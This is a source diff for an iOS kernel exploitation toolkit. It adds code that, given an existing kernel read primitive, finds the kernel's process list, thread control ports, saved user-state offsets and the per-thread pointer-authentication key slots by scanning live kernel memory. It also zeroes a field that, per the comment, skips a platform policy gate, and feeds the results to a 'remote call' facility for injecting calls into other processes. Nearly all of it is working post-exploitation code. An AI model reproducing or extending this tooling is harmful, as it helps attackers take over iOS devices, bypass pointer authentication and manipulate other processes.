@@ -397,9 +397,273 @@ static BOOL RCResolveProcNames(RCDemoLayout *layout, NSString **error)
     return YES;
 }
 
+// --- Supplemental live proofs for targets without a static offsets table ---
+// Used only when KRWDuoRemoteCallOffsetsForCurrentTarget() is NULL. Every
+// field is derived from live kernel reads with a unique-match structural
+// proof and fails closed (leaves the target in file-tools-only mode) on any
+// ambiguity. Nothing here writes kernel memory.
+typedef struct {
+    uint64_t allprocRuntime;  // verified runtime address of the allproc list head
+    uint32_t userState;       // thread_machine_user_state
+    uint32_t controlPort;     // thread_control_port
+    uint32_t ropPid;          // thread_rop_pid
+    uint32_t jopPid;          // thread_jop_pid
+} RCDynamicSupplemental;
+
+static RCDynamicSupplemental gDynamicSupp;
+static BOOL gDynamicSuppReady;
+static BOOL gDynamicEffectiveBuilt;
+static KRWDuoRemoteCallOffsets gDynamicEffective;
+
+static BOOL RCDynReadCanonicalWord(uint64_t address, uint32_t bits,
+                                  uint64_t *value)
+{
+    uint64_t raw = 0;
+    if (!RCRead(address, &raw, sizeof(raw))) return NO;
+    *value = RCPointerForAccess(raw, bits);
+    return YES;
+}
+
+// Walk p_list.le_prev (+0x8) from self_proc towards the head. For a non-first
+// node le_prev is &prevProc->le_next (prevProc + 0 here), whose first word
+// points back at cur. For the first node le_prev points at &allproc.lh_first
+// inside the static kernel image: its first word is the first proc and that
+// proc's le_prev points back at the list head.
+static BOOL RCDynFindAllproc(const RCDemoLayout *layout, uint64_t kernelBase,
+                             uint64_t *outAllproc)
+{
+    const uint32_t bits = layout->kernel_va_bits;
+    const uint64_t windowLo = kernelBase - 0x4000000ULL;
+    const uint64_t windowHi = kernelBase + 0x10000000ULL;
+    uint64_t cur = layout->self_proc;
+    if (!cur) return NO;
+    for (unsigned step = 0; step < 4096 && cur; ++step) {
+        uint64_t prev = 0;
+        if (!RCDynReadCanonicalWord(cur + 8, bits, &prev)) return NO;
+        if (RCKernelPointer(prev, bits) && prev >= windowLo && prev < windowHi) {
+            uint64_t first = 0, firstPrev = 0;
+            if (RCDynReadCanonicalWord(prev, bits, &first) &&
+                RCKernelPointer(first, bits) &&
+                RCDynReadCanonicalWord(first + 8, bits, &firstPrev) &&
+                firstPrev == prev) {
+                *outAllproc = prev;
+                return YES;
+            }
+            return NO;
+        }
+        if (!RCKernelPointer(prev, bits)) return NO;
+        uint64_t nextBack = 0;
+        if (!RCDynReadCanonicalWord(prev, bits, &nextBack) || nextBack != cur)
+            return NO;
+        cur = prev;
+    }
+    return NO;
+}
+
+// thread_machine_user_state is 0x108 or 0x110 across every iOS 27 table. It
+// points at an arm_saved_state whose flavor is 0x15 (checked by Duo itself)
+// and whose saved stack pointer is 16-byte-aligned userspace. Require one hit.
+static BOOL RCDynFindUserStateOffset(uint32_t bits, uint64_t thread,
+                                     uint32_t *outOffset)
+{
+    const uint32_t candidates[2] = {0x108, 0x110};
+    uint32_t found = 0, count = 0;
+    for (unsigned i = 0; i < 2; ++i) {
+        uint64_t u = 0;
+        if (!RCDynReadCanonicalWord(thread + candidates[i], bits, &u) ||
+            !RCKernelPointer(u, bits)) continue;
+        uint32_t flavor = 0;
+        uint64_t sp = 0;
+        if (!RCRead(u, &flavor, sizeof(flavor)) ||
+            !RCRead(u + 0x100, &sp, sizeof(sp))) continue;
+        if (flavor == 0x15 && (sp & 0xf) == 0 && sp >= 0x10000ULL &&
+            sp < 0x0000001000000000ULL) {
+            found = candidates[i];
+            ++count;
+        }
+    }
+    if (count != 1) return NO;
+    *outOffset = found;
+    return YES;
+}
+
+// thread_control_port holds the thread's control ipc_port: io_bits type 13
+// (IKOT_THREAD_CONTROL, same check as Duo) and ip_kobject pointing back at
+// this thread. Scan the narrow neighbourhood of the list link and require 1.
+static BOOL RCDynFindControlPortOffset(uint32_t bits, uint64_t thread,
+                                       uint32_t kobjectOffset,
+                                       uint32_t *outOffset)
+{
+    uint32_t found = 0, count = 0;
+    for (uint32_t off = 0x420; off <= 0x470; off += 8) {
+        uint64_t port = 0, kobject = 0;
+        uint32_t portBits = 0;
+        if (!RCDynReadCanonicalWord(thread + off, bits, &port)) continue;
+        if (!RCRead(port, &portBits, sizeof(portBits)) ||
+            !RCDynReadCanonicalWord(port + kobjectOffset, bits, &kobject))
+            continue;
+        if ((portBits & 0xffu) == 13u && kobject == thread) {
+            found = off;
+            ++count;
+        }
+    }
+    if (count != 1) return NO;
+    *outOffset = found;
+    return YES;
+}
+
+// Per-thread PAC keys appear as the {0, rop_key, jop_key} triple in struct
+// thread, and the 16-byte (rop_key, jop_key) pair is also present in struct
+// task (jinsb inj_discover invariant). Random keys make a second match
+// essentially impossible; still require exactly one hit.
+static BOOL RCDynFindPACKeyOffsets(uint64_t task, uint64_t thread,
+                                   uint32_t *outRop, uint32_t *outJop)
+{
+    uint8_t tb[0x600], kb[0x680];
+    if (!RCRead(thread, tb, sizeof(tb)) || !RCRead(task, kb, sizeof(kb)))
+        return NO;
+    uint32_t found = 0, count = 0;
+    for (uint32_t o = 0x190; o <= 0x220; o += 8) {
+        uint64_t t3[3];
+        memcpy(t3, tb + o - 16, sizeof(t3));
+        if (t3[0] != 0 || !t3[1] || !t3[2] || t3[1] == t3[2]) continue;
+        BOOL hit = NO;
+        for (size_t k = 0; k + 16 <= sizeof(kb); k += 8) {
+            if (memcmp(kb + k, &t3[1], 16) == 0) { hit = YES; break; }
+        }
+        if (hit) { found = o; ++count; }
+    }
+    if (count != 1) return NO;
+    *outJop = found;
+    *outRop = found - 8;
+    return YES;
+}
+
+static void RCComputeDynamicSupplemental(const RCDemoLayout *layout)
+{
+    gDynamicSupp = (RCDynamicSupplemental){0};
+    gDynamicSuppReady = NO;
+    if (!layout || !layout->self_proc || !layout->self_task ||
+        !layout->task_shared_region_slide ||
+        layout->ipc_port_kobject == 0) return;
+    KRWInfo info = krw_info();
+    RCDynamicSupplemental s = {0};
+    uint64_t firstThread = 0;
+    if (!RCDynReadCanonicalWord(layout->self_task + RCTaskThreadsOffset,
+                                layout->kernel_va_bits, &firstThread) ||
+        !RCKernelPointer(firstThread, layout->kernel_va_bits)) return;
+    if (!RCDynFindAllproc(layout, info.kernelBase, &s.allprocRuntime) ||
+        !RCDynFindUserStateOffset(layout->kernel_va_bits, firstThread,
+                                  &s.userState) ||
+        !RCDynFindControlPortOffset(layout->kernel_va_bits, firstThread,
+                                    layout->ipc_port_kobject, &s.controlPort) ||
+        !RCDynFindPACKeyOffsets(layout->self_task, firstThread,
+                                &s.ropPid, &s.jopPid)) return;
+    gDynamicSupp = s;
+    gDynamicSuppReady = YES;
+}
+
+static const KRWDuoRemoteCallOffsets *RCDynamicEffectiveOffsets(void)
+{
+    static pthread_mutex_t dynLock = PTHREAD_MUTEX_INITIALIZER;
+    pthread_mutex_lock(&dynLock);
+    if (!gLayoutReady || !gDynamicSuppReady) {
+        pthread_mutex_unlock(&dynLock);
+        return NULL;
+    }
+    if (gDynamicEffectiveBuilt) {
+        pthread_mutex_unlock(&dynLock);
+        return &gDynamicEffective;
+    }
+    const RCDemoLayout *layout = RCDemoCurrentLayout();
+    if (!layout) {
+        pthread_mutex_unlock(&dynLock);
+        return NULL;
+    }
+    KRWInfo info = krw_info();
+    uint64_t taskDelta = layout->self_task - layout->self_proc;
+    if (layout->self_task <= layout->self_proc ||
+        taskDelta > 0x10000 || gDynamicSupp.allprocRuntime <= info.kernelSlide ||
+        layout->pid_hash_descriptor <= info.kernelSlide ||
+        !layout->task_shared_region_slide) {
+        pthread_mutex_unlock(&dynLock);
+        return NULL;
+    }
+
+    KRWDuoRemoteCallOffsets e;
+    memset(&e, 0, sizeof(e));
+    e.allproc = gDynamicSupp.allprocRuntime - info.kernelSlide;
+    e.pid_hash_descriptor = layout->pid_hash_descriptor - info.kernelSlide;
+    e.platform_task_policy = 0;  // 0 skips the policy gate in Duo.
+
+    // Constants identical across every iOS 27 offset table.
+    e.proc_ro_ucred = 0x30;
+    e.proc_sigacts = 0x190;
+    e.proc_sigmask = 0x548;
+    e.proc_sigignore = 0x54c;
+    e.proc_sigcatch = 0x550;
+    e.task_map = 0x28;
+    e.task_map_access_flags = 0x6c8;
+    e.vm_map_pmap = 0x58;
+    e.pmap_tte = 0x0;
+    e.pmap_ttep = 0x8;
+    e.pmap_min = 0x10;
+    e.pmap_max = 0x18;
+    e.pmap_pt_attr = 0x20;
+
+    e.proc_list_next = layout->proc_list_next;
+    e.proc_ro = layout->proc_ro;
+    e.proc_pid = layout->proc_pid;
+    e.proc_name = layout->proc_name_count ? layout->proc_name[0] : 0x55c;
+    e.proc_task = (uint32_t)taskDelta;
+    e.proc_pid_hash_link = layout->proc_pid_hash_link;
+    e.proc_ro_task = layout->proc_ro_task;
+    e.task_threads = layout->task_threads;
+    e.task_itk_space = layout->task_itk_space;
+    e.task_exc_guard = layout->task_exc_guard;
+    e.task_shared_region_slide = layout->task_shared_region_slide;
+
+    e.thread_task_threads = layout->thread_task_threads;
+    e.thread_t_tro = layout->thread_t_tro;
+    e.thread_options = layout->thread_options;
+    e.thread_machine_flags = layout->thread_machine_flags;
+    e.thread_control_port = gDynamicSupp.controlPort;
+    e.thread_machine_user_state = gDynamicSupp.userState;
+    e.thread_machine_kstackptr = layout->thread_machine_kstackptr;
+    e.thread_rop_pid = gDynamicSupp.ropPid;
+    e.thread_jop_pid = gDynamicSupp.jopPid;
+    e.thread_mutex_lck_mtx_data = layout->thread_mutex_lck_mtx_data;
+    e.thread_ctid = layout->thread_ctid;
+    e.thread_mach_exc_os_reason = layout->thread_mach_exc_os_reason;
+    e.thread_mach_exc_type = layout->thread_mach_exc_type;
+    e.thread_mach_exc_code = layout->thread_mach_exc_code;
+    e.thread_mach_exc_subcode = layout->thread_mach_exc_subcode;
+    e.thread_ipc_active = layout->thread_ipc_active;
+    e.thread_ast = layout->thread_ast;
+    e.thread_ro_owner = layout->thread_ro_owner;
+    e.thread_ro_proc = layout->thread_ro_proc;
+    e.thread_ro_task = layout->thread_ro_task;
+    e.thread_ro_exc_actions = layout->thread_ro_exc_actions;
+    e.proc_ro_task = layout->proc_ro_task;
+    e.exception_action_size = layout->exception_action_size;
+    e.tro_lock_return = layout->tro_lock_return;
+    e.tro_spill_from_fp = layout->tro_spill_from_fp;
+    e.arm_kernel_saved_state_sp = layout->arm_kernel_saved_state_sp;
+    e.ipc_space_table = layout->ipc_space_table;
+    e.ipc_entry_object = layout->ipc_entry_object;
+    e.ipc_entry_size = layout->ipc_entry_size;
+    e.ipc_port_kobject = layout->ipc_port_kobject;
+
+    gDynamicEffective = e;
+    gDynamicEffectiveBuilt = YES;
+    pthread_mutex_unlock(&dynLock);
+    return &gDynamicEffective;
+}
+
 BOOL RCDemoResolveTarget(NSString **error)
 {
     RCDemoLayout layout = {0};
+    gDynamicSuppReady = NO;
     KRWRemoteCallStackLayout stack = {0};
     KRWInfo info = krw_info();
     if (!krw_is_ready() || info.kernelBase == 0 ||
@@ -440,6 +704,9 @@ BOOL RCDemoResolveTarget(NSString **error)
     }
     gLayout = layout;
     gLayoutReady = YES;
+    if (KRWDuoRemoteCallOffsetsForCurrentTarget() == NULL) {
+        RCComputeDynamicSupplemental(&gLayout);
+    }
     return YES;
 }
 
@@ -630,7 +897,7 @@ pid_t RCDemoPIDForName(const char *name)
 const KRWDuoRemoteCallOffsets *KRWDuoRemoteCallOffsetsEffective(void) {
     const KRWDuoRemoteCallOffsets *base =
         KRWDuoRemoteCallOffsetsForCurrentTarget();
-    if (!base) return NULL;
+    if (!base) return RCDynamicEffectiveOffsets();
 
     static pthread_mutex_t lock = PTHREAD_MUTEX_INITIALIZER;
     static KRWDuoRemoteCallOffsets effective;
